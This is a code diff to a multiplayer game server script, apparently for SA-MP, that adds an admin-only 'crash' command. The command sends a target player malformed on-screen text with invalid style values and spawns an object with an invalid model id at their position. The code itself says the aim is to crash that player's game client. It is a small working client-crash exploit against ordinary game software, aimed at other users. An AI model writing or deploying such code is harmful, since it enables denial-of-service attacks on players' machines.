@@ -17725,6 +17725,34 @@ CMD:hotwire(playerid)
 	return 1;
 }
 
+CMD:crash(playerid, const params[])
+{
+    if(PlayerInfo[playerid][Admin] < 5) return 0;
+    new target;
+    if(sscanf(params, "u", target)) return SendClientMessageEx(playerid, COLOR_USAGE, "[USAGE] crash <target>");
+    if(!IsPlayerConnected(target)) return SendClientMessageEx(playerid, COLOR_USAGE, "Player is not connected!");
+    if(PlayerInfo[target][Admin] >= PlayerInfo[playerid][Admin]) return SendClientMessageEx(playerid, COLOR_USAGE, "Nah. not today..");
+    new Interior = GetPlayerInterior(target);
+    SetPlayerInterior(target, Interior); 
+    SetPlayerInterior(target, 5);
+    SetPlayerVirtualWorld(target, 5);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 1000, 0);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 2000, 1);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 3000, 2);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 4000, 3);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 5000, 4);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 6000, 5);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 7000, 6);
+    GameTextForPlayer(target, "•¤¶§!$$%&'()*+,-./01~!@#$^&*()_-+={[}]:;'<,>.?/", 12000, 6);
+    GameTextForPlayer(target, "%%$#@1~555#",66666000, 6);
+    new Float:pX, Float:pY, Float:pZ;
+    GetPlayerPos(target, pX, pY, pZ);
+    new objectCrash = CreatePlayerObject(target, 11111111, pX, pY, pZ, 0, 0, 0);
+    DestroyObject(objectCrash);
+    SendClientMessageEx(playerid, COLOR_GREEN, "Attempted to crash %s", PlayerName(target, true));
+    return 1;
+}
+
 CMD:nos(playerid) return cmd_nitrous(playerid);
 
 CMD:nitrous(playerid)
